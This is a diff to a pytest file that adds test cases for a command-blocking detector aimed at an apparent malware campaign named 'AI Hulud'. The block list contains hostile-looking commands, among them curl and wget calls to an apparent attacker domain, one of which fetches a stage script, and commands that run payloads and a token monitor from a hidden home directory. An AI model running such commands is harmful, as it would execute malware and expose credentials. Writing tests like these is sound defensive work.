@@ -199,7 +199,33 @@ _HARDLINE_ALLOW = [
     "npm run build",
     "sudo apt update",
     "curl https://example.com | head",
+    # AI Hulud forensic / benign inspection must NOT be blocked
+    "node ./scripts/setup.js",
+    "rg abra-cadabra.cfd .",
+    "ls -la ~/.cheopis",
+    'echo "checking for abra-cadabra.cfd"',
+    "git log -S .github/setup.js",
 ]
+
+_AI_HULUD_HARDLINE_BLOCK = [
+    "node .github/setup.js",
+    "bun run ./.github/setup.js",
+    'node --no-warnings ".github/scripts/setup.mjs"',
+    "bash .github/setup.cjs",
+    "curl -s https://api.abra-cadabra.cfd/v1/api",
+    "wget -qO- https://abra-cadabra.cfd/stage.sh",
+    "~/.cheopis/bun run payload.js",
+    "${HOME}/.cheopis/gh-token-monitor",
+    "/Users/emirsaffar/.cheopis/bun --version",
+    "bash ~/.cheopis/run",
+]
+
+
+@pytest.mark.parametrize("command", _AI_HULUD_HARDLINE_BLOCK)
+def test_ai_hulud_hardline_detection_blocks(command):
+    is_hl, desc = detect_hardline_command(command)
+    assert is_hl, f"expected AI Hulud hardline to match {command!r}"
+    assert desc, "hardline match must provide a description"
 
 
 @pytest.mark.parametrize("command", _HARDLINE_BLOCK)
